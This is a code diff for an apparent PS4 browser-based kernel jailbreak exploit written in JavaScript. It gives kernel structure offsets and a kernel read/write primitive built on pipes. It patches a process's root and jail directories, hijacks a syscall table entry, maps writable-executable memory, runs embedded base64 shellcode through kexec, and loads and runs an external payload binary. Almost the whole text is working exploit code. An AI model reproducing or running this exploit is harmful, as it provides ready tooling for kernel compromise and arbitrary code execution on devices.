@@ -1,39 +1,15 @@
 //#region Constants
 const PAGE_SIZE = 0x4000;
-const UCRED_SIZE = 0x168;
-const KQUEUE_SIZE = 0x120;
-const TCP_INFO_SIZE = 0xec;
 
 const F_SETFL = 4;
-const O_RDWR = 2;
 const O_NONBLOCK = 4;
-const O_CREAT = 0x200;
 const FIOSETOWN = 0x8004667c;
 
-const AF_UNIX = 1;
 const AF_INET = 2;
-const AF_ROUTE = 17;
-const AF_INET6 = 28;
-const SOCK_STREAM = 1;
-const SOCK_DGRAM = 2;
-const SOCK_RAW = 3;
-const SOL_SOCKET = 0xffff;
-const SO_REUSEADDR = 4;
-const SO_LINGER = 0x80;
-const SO_SNDBUF = 0x1001;
 
-const IPPROTO_TCP = 6;
-const IPPROTO_UDP = 17;
 const IPPROTO_IPV6 = 41;
 
-const TCP_INFO = 32;
-const TCPS_ESTABLISHED = 4;
-
-const IPV6_2292PKTOPTIONS = 25;
-const IPV6_PKTINFO = 46;
-const IPV6_NEXTHOP = 48;
 const IPV6_RTHDR = 51;
-const IPV6_TCLASS = 61;
 
 const RTP = 0x100;
 const RTP_SET = 1;
@@ -50,6 +26,15 @@ const MAP_FIXED = 0x10;
 const MAP_ANONYMOUS = 0x1000;
 
 const SYSCORE_AUTHID = new BInt('0x4800000000000007');
+const MAIN_CORE = 7;
+
+const k_proc_pid = 0xb0;
+const k_pipe_sigio = 0xd0;
+const k_filedesc_sizeof = 8;
+const k_filedesc_fdt_ofiles = 0;
+const k_in6p_outputopts = 0x118;
+const k_ip6po_rthdr = 0x68;
+const k_ip6po_tclass = 0xb0;
 
 const master_pipe = new Array(2);
 const victim_pipe = new Array(2);
@@ -63,8 +48,8 @@ let allproc = undefined;
 
 let kv = undefined;
 
-fn.pthread_create = new NativeFunction(webkit_base.add(impl.wk_pthread_create), 'number');
-fn.pthread_join = new NativeFunction(webkit_base.add(impl.wk_pthread_join), 'number');
+fn.pthread_create = new NativeFunction(webkit_base.add(constants.wk_pthread_create), 'number');
+fn.pthread_join = new NativeFunction(webkit_base.add(constants.wk_pthread_join), 'number');
 
 fn.read = new NativeFunction(0x3, 'bint');
 fn.write = new NativeFunction(0x4, 'bint');
@@ -158,11 +143,11 @@ class KernelView extends DataView {
   }
 
   flush() {
-    if (fn.write.invoke(this.master_pipe[1], this.pipe_buf.addr, pipebuf.sizeof) === -1n) {
+    if (fn.write.invoke(this.master_pipe[1], this.pipe_buf.addr, pipebuf.sizeof).eq(-1)) {
       throw new SyscallError(`Unable to write to fd ${this.master_pipe[1]} !!`);
     }
 
-    if (fn.read.invoke(this.master_pipe[0], this.pipe_buf.addr, pipebuf.sizeof) === -1n) {
+    if (fn.read.invoke(this.master_pipe[0], this.pipe_buf.addr, pipebuf.sizeof).eq(-1)) {
       throw new SyscallError(`Unable to read from fd ${this.master_pipe[0]} !!`);
     }
   }
@@ -349,70 +334,23 @@ function set_rtprio(value) {
   mem.free(prio.addr);
 }
 
-function build_rthdr(addr, size) {
-  mem.bset(addr, size);
-
-  const rthdr0 = ip6_rthdr0.new(addr);
-
-  const in6_count = Math.floor((size - ip6_rthdr0.sizeof) / in6_addr.sizeof);
-
-  rthdr0.ip6r0_nxt = 0;
-  rthdr0.ip6r0_len = in6_count * 2;
-  rthdr0.ip6r0_type = 0;
-  rthdr0.ip6r0_segleft = in6_count;
-
-  return ip6_rthdr0.sizeof + in6_addr.sizeof * in6_count;
-}
-
-function get_rthdr(sock, size) {
-  const leak_rthdr0_len_addr = mem.alloc(4);
-  arw.view(leak_rthdr0_len_addr).setInt32(0, size, true);
-
-  if (fn.getsockopt.invoke(sock, IPPROTO_IPV6, IPV6_RTHDR, leak_rthdr0_addr, leak_rthdr0_len_addr) === -1) {
-    throw new SyscallError(`Unable to get socket option for fd ${sock} !!`);
-  }
-
-  const leak_rthdr0_len = arw.view(leak_rthdr0_len_addr).getInt32(0, true);
-
-  mem.free(leak_rthdr0_len_addr);
-
-  return leak_rthdr0_len;
-}
-
-function set_rthdr(sock) {
-  if (fn.setsockopt.invoke(sock, IPPROTO_IPV6, IPV6_RTHDR, spray_rthdr0_addr, spray_rthdr0_len) === -1) {
-    throw new SyscallError(`Unable to set socket option for fd ${sock} !!`);
-  }
-}
-
-function free_rthdr(sock) {
-  if (fn.setsockopt.invoke(sock, IPPROTO_IPV6, IPV6_RTHDR, 0, 0) === -1) {
-    throw new SyscallError(`Unable to set socket option for fd ${sock} !!`);
-  }
-}
-
-function make_socket(domain, type, protocol = 0) {
-  const sock = fn.socket.invoke(domain, type, protocol);
-  if (sock === -1) {
-    throw new SyscallError('Unable to create socket !!');
-  }
-
-  return sock;
-}
-
-function make_socketpair(domain, type, protocol = 0) {
+function make_pipe() {
   const pair_addr = mem.alloc(8);
 
-  if (fn.socketpair.invoke(domain, type, protocol, pair_addr) === -1) {
-    throw new SyscallError('Unable to create socket pair !!');
+  if (!fn.hasOwnProperty('pipe')) {
+    fn.pipe = new NativeFunction(0x2a, 'number');
   }
 
-  const sock0 = arw.view(pair_addr).getInt32(0, true);
-  const sock1 = arw.view(pair_addr).getInt32(4, true);
+  if (fn.pipe.invoke(pair_addr) === -1) {
+    throw new SyscallError('Unable to create pipe !!');
+  }
+
+  const rp = arw.view(pair_addr).getInt32(0, true);
+  const wp = arw.view(pair_addr).getInt32(4, true);
 
   mem.free(pair_addr);
 
-  return [sock0, sock1];
+  return [rp, wp];
 }
 
 function make_karw_pipe() {
@@ -421,59 +359,6 @@ function make_karw_pipe() {
 
   logger.debug(`master_pipe: ${master_pipe}`);
   logger.debug(`victim_pipe: ${victim_pipe}`);
-}
-
-function free_karw_pipe() {
-  if (kv === undefined) {
-    for (const fd of master_pipe) {
-      if (!Number.isFinite(fd) || fd === 0) {
-        continue;
-      }
-
-      if (fn.close.invoke(fd) === -1) {
-        throw new SyscallError(`Unable to close fd ${fd} !!`);
-      }
-    }
-
-    for (const fd of victim_pipe) {
-      if (!Number.isFinite(fd) || fd === 0) {
-        continue;
-      }
-
-      if (fn.close.invoke(fd) === -1) {
-        throw new SyscallError(`Unable to close fd ${fd} !!`);
-      }
-    }
-  }
-}
-
-function name2oid(name) {
-  if (typeof name !== 'string') {
-    throw new Error('Not a string !!');
-  }
-
-  if (name.length === 0) {
-    throw new Error('Empty string !!');
-  }
-
-  const parts = name.split('.');
-  if (parts.some((part) => part.trim().length === 0)) {
-    throw new Error('Invalid format !!');
-  }
-
-  const oid = new Uint32Array([0, 3]); // sysctl.name2oid
-  const mib = new Uint32Array(parts.length);
-
-  const mib_len = mem.alloc(8);
-  arw.view(mib_len).setUint32(0, mib.byteLength, true);
-
-  if (fn.sysctl.invoke(oid.buffer.data(), oid.length, mib.buffer.data(), mib_len, name, name.length) === -1) {
-    throw new SyscallError('Unable to sysctl !!');
-  }
-
-  mem.free(mib_len);
-
-  return mib;
 }
 
 function kview(addr) {
@@ -492,10 +377,6 @@ function fget(fd) {
   return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, true);
 }
 
-function fput(fd, fp) {
-  return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, fp, true);
-}
-
 function fhold(fp) {
   const f_count = kview(fp).getInt32(0x28, true);
   kview(fp).setInt32(0x28, f_count + 1, true);
@@ -506,22 +387,6 @@ function get_in6p_outputopts(fd) {
   const f_data = kview(fp).getBInt(0, true);
   const so_pcb = kview(f_data).getBInt(0x18, true);
   return kview(so_pcb).getBInt(k_in6p_outputopts, true); // in6p_outputopts
-}
-
-function get_pktinfo_from_so(fd) {
-  return kview(get_in6p_outputopts(fd)).getBInt(0x10, true); // ip6po_pktinfo
-}
-
-function get_rthdr_from_so(fd) {
-  return kview(get_in6p_outputopts(fd)).getBInt(k_ip6po_rthdr, true); // ip6po_rthdr
-}
-
-function remove_pktinfo_from_so(fd) {
-  kview(get_in6p_outputopts(fd)).setBInt(0x10, 0, true); // ip6po_pktinfo
-}
-
-function remove_rthdr_from_so(fd) {
-  kview(get_in6p_outputopts(fd)).setBInt(k_ip6po_rthdr, 0, true); // ip6po_rthdr
 }
 
 function inc_karw_pipe_refcnt() {
@@ -541,6 +406,17 @@ function pfind(pid) {
   }
 
   return p;
+}
+
+function patch_proc(p, kp) {
+  const p_fd = kview(p).getBInt(0x48, true);
+  const kp_fd = kview(kp).getBInt(0x48, true);
+
+  // Allow root file system access
+  const root_vnode = kview(kp_fd).getBInt(0x10, true);
+
+  kview(p_fd).setBInt(0x10, root_vnode, true); // fd_rdir
+  kview(p_fd).setBInt(0x18, root_vnode, true); // fd_jdir
 }
 
 function find_all_proc() {
@@ -588,6 +464,97 @@ function find_all_proc() {
   }
 }
 
+async function post_jailbreak() {
+  const sysent_661_addr = kernel_base.add(constants.k_sysent_661);
+  logger.debug(`sysent_661_addr: ${sysent_661_addr}`);
+
+  const jmp_qword_ptr_rsi_addr = kernel_base.add(constants.k_jmp_qword_ptr_rsi);
+  logger.debug(`jmp_qword_ptr_rsi_addr: ${jmp_qword_ptr_rsi_addr}`);
+
+  const sy_narg = kview(sysent_661_addr).getUint32(0, true);
+  const sy_call = kview(sysent_661_addr).getBInt(8, true);
+  const sy_thrcnt = kview(sysent_661_addr).getUint32(0x2c, true);
+
+  logger.debug(`sy_narg: ${sy_narg}`);
+  logger.debug(`sy_call: ${sy_call}`);
+  logger.debug(`sy_thrcnt: ${sy_thrcnt}`);
+
+  kview(sysent_661_addr).setUint32(0, 2, true);
+  kview(sysent_661_addr).setBInt(8, jmp_qword_ptr_rsi_addr, true);
+  kview(sysent_661_addr).setUint32(0x2c, 1, true);
+
+  const shellcode_u8 = Uint8Array.from(atob(constants.k_shellcode), (c) => c.charCodeAt(0));
+
+  const size = shellcode_u8.length.alignUp(PAGE_SIZE);
+  const prot = PROT_READ | PROT_WRITE | PROT_EXEC;
+  const flags = MAP_SHARED | MAP_FIXED;
+
+  const exec_fd = fn.jitshm_create.invoke(0, size, prot);
+  logger.debug(`exec_fd: ${exec_fd}`);
+  if (exec_fd === -1) {
+    throw new SyscallError('Unablet to create JIT shared memory with rwx !!');
+  }
+
+  const mapping_addr = new BInt('0x920100000');
+
+  if (fn.mmap.invoke(mapping_addr, size, prot, flags, exec_fd, 0).eq(-1)) {
+    throw new SyscallError(`Unable to map memory with size ${size} with rwx !!`);
+  }
+
+  mem.copy(mapping_addr, shellcode_u8.buffer.data(), shellcode_u8.length);
+
+  const ret = fn.kexec.invoke(mapping_addr);
+  logger.debug(`kexec_ret: ${ret}`);
+  if (ret === -1) {
+    throw new SyscallError(`Unable to kexec ${mapping_addr} !!`);
+  }
+
+  kview(sysent_661_addr).setUint32(0, sy_narg, true);
+  kview(sysent_661_addr).setBInt(8, sy_call, true);
+  kview(sysent_661_addr).setUint32(0x2c, sy_thrcnt, true);
+
+  await load_bin();
+}
+
+async function load_bin() {
+  const bin_u8 = await load_file('src/ps4/payload.bin');
+
+  const size = bin_u8.length.alignUp(PAGE_SIZE);
+  const prot = PROT_READ | PROT_WRITE | PROT_EXEC;
+  const flags = MAP_PRIVATE | MAP_ANONYMOUS;
+
+  const entry_addr = fn.mmap.invoke(0, size, prot, flags, -1, 0);
+  logger.debug(`entry_addr: ${entry_addr}`);
+  if (entry_addr.eq(-1)) {
+    throw new SyscallError(`Unable to map memory with size ${size} !!`);
+  }
+
+  mem.copy(entry_addr, bin_u8.buffer.data(), bin_u8.length);
+
+  const pthread_addr_addr = mem.alloc(8);
+
+  if (fn.pthread_create.invoke(pthread_addr_addr, 0, entry_addr, 0)) {
+    throw new Error('Unable to create bin thread !!');
+  }
+
+  const pthread_addr = arw.view(pthread_addr_addr).getBInt(0, true);
+  const pthread_id = arw.view(pthread_addr).getBInt(0, true);
+
+  logger.info(`Created bin thread with id ${pthread_id} !!`);
+
+  const ret_addr = mem.alloc(8);
+
+  if (fn.pthread_join.invoke(pthread_addr, ret_addr)) {
+    throw new Error(`Unable to join thread ${pthread_id} !!`);
+  }
+
+  const ret = arw.view(ret_addr).getInt32(0, true);
+
+  logger.info(`bin returned ${ret} !!`);
+
+  mem.free(pthread_addr_addr);
+}
+
 function jailbreak() {
   logger.info('Initiate jailbreak...');
 
@@ -616,6 +583,33 @@ function jailbreak() {
 
   logger.info('Achieved jailbreak !!');
 }
+async function exploit() {
+  // if (version.major < 12 || (version.major === 12 && version.minor <= 2)) {
+  //   await load_script('src/lapse.js');
+  // } else {
+  //   throw new Error(`${version} exploit is WIP`);
+  // }
+
+  await load_script('src/ps4/afterglow.js');
+  await exploit_main();
+}
+
+function notify(msg) {
+  const request = NotificationRequest.new();
+
+  const u8 = new TextEncoder().encode(msg);
+  request.message.set(u8);
+
+  const fd = fn.open.invoke('/dev/notification0', 1, 0);
+  if (fd < 0) {
+    throw new SyscallError('Unable to open /dev/notification0 !!');
+  }
+
+  fn.write.invoke(fd, request.addr, NotificationRequest.sizeof);
+  fn.close.invoke(fd);
+
+  mem.free(request.addr);
+}
 
 async function kernel_main() {
   logger.info('===KERNEL===');
@@ -631,7 +625,7 @@ async function kernel_main() {
     notify('Jailbroken !!');
 
     await post_jailbreak();
-  }
+  }else await load_bin();
 
   logger.info('===END===');
 }
@@ -671,5 +665,23 @@ const pipebuf = new Struct('pipebuf', [
   { type: 'Uint32', name: 'out' },
   { type: 'Uint32', name: 'size' },
   { type: 'Uint64', name: 'buffer' },
+]);
+
+const NotificationRequest = new Struct('NotificationRequest', [
+  { type: 'Int32', name: 'type' },
+  { type: 'Int32', name: 'reqId' },
+  { type: 'Int32', name: 'priority' },
+  { type: 'Int32', name: 'msg_id' },
+  { type: 'Int32', name: 'target_id' },
+  { type: 'Int32', name: 'user_id' },
+  { type: 'Int32', name: 'unk1' },
+  { type: 'Int32', name: 'unk2' },
+  { type: 'Int32', name: 'app_id' },
+  { type: 'Int32', name: 'error_num' },
+  { type: 'Int32', name: 'unk3' },
+  { type: 'Uint8', name: 'use_icon_image_uri' },
+  { type: 'Uint8', name: 'message', count: 1024 },
+  { type: 'Uint8', name: 'icon_uri', count: 1024 },
+  { type: 'Uint8', name: 'unk', count: 1024 },
 ]);
 //#endregion
